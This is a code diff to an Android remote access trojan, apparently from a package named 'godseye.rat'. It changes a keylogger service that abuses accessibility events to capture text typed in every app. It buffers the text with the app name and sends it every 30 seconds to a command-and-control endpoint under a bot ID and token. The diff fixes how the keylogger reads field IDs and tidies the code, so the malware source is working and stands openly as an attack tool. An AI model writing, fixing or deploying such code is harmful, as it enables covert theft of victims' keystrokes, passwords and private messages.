@@ -2,8 +2,8 @@ package com.godseye.rat
 
 import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.AccessibilityServiceInfo
-import android.os.Build
 import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
 import org.json.JSONObject
 import java.io.OutputStream
 import java.net.HttpURLConnection
@@ -13,14 +13,13 @@ import java.util.concurrent.TimeUnit
 
 class KeylogService : AccessibilityService() {
 
-    private val exec    = Executors.newSingleThreadScheduledExecutor()
-    private val buffer  = StringBuilder()
-    private var lastPkg = ""
+    private val exec      = Executors.newSingleThreadScheduledExecutor()
+    private val buffer    = StringBuilder()
+    private var lastPkg   = ""
     private var lastField = ""
 
     override fun onServiceConnected() {
         ScreenInteract.svc = this
-
         val info = AccessibilityServiceInfo().apply {
             eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED or
                          AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED or
@@ -32,7 +31,6 @@ class KeylogService : AccessibilityService() {
             notificationTimeout = 100
         }
         serviceInfo = info
-
         exec.scheduleAtFixedRate({ flush() }, 30, 30, TimeUnit.SECONDS)
     }
 
@@ -40,15 +38,19 @@ class KeylogService : AccessibilityService() {
         event ?: return
         val pkg = event.packageName?.toString() ?: ""
 
-        // viewIdResourceName is API 18+ — minSdk is 24 so this is always safe
-        val field = event.viewIdResourceName ?: ""
+        // Get view ID from the source node — this is correct API for all SDK 24+
+        // AccessibilityEvent.viewIdResourceName does NOT exist; the field is on
+        // AccessibilityNodeInfo, accessed via event.source
+        val field: String = try {
+            val src: AccessibilityNodeInfo? = event.source
+            src?.viewIdResourceName ?: ""
+        } catch (_: Throwable) { "" }
 
         when (event.eventType) {
             AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> {
                 if (pkg != lastPkg) {
                     if (buffer.isNotEmpty()) flush()
-                    lastPkg   = pkg
-                    lastField = ""
+                    lastPkg = pkg; lastField = ""
                 }
             }
             AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
@@ -74,37 +76,26 @@ class KeylogService : AccessibilityService() {
     }
 
     private fun flush() {
-        val text = synchronized(buffer) {
-            val s = buffer.toString()
-            buffer.clear()
-            s
-        }
+        val text = synchronized(buffer) { val s = buffer.toString(); buffer.clear(); s }
         if (text.isBlank()) return
         Config.load(this)
         if (!Config.ready()) return
         val payload = JSONObject()
-            .put("type", "keylog")
-            .put("pkg",  lastPkg)
-            .put("text", text)
-            .put("ts",   System.currentTimeMillis())
-            .put("bot",  Config.botId)
-            .toString()
+            .put("type", "keylog").put("pkg", lastPkg)
+            .put("text", text).put("ts", System.currentTimeMillis())
+            .put("bot", Config.botId).toString()
         Thread {
             try {
                 val conn = URL("${Config.httpBase()}/api/bot/event").openConnection()
                            as HttpURLConnection
-                conn.requestMethod = "POST"
-                conn.doOutput      = true
-                conn.connectTimeout = 8_000
-                conn.readTimeout    = 8_000
+                conn.requestMethod = "POST"; conn.doOutput = true
+                conn.connectTimeout = 8_000; conn.readTimeout = 8_000
                 conn.setRequestProperty("Content-Type", "application/json")
                 conn.setRequestProperty("X-Bot-Id", Config.botId)
                 conn.setRequestProperty("X-Token",  Config.tokenHash)
                 val out: OutputStream = conn.outputStream
-                out.write(payload.toByteArray(Charsets.UTF_8))
-                out.flush()
-                conn.responseCode
-                conn.disconnect()
+                out.write(payload.toByteArray(Charsets.UTF_8)); out.flush()
+                conn.responseCode; conn.disconnect()
             } catch (_: Throwable) {}
         }.start()
     }
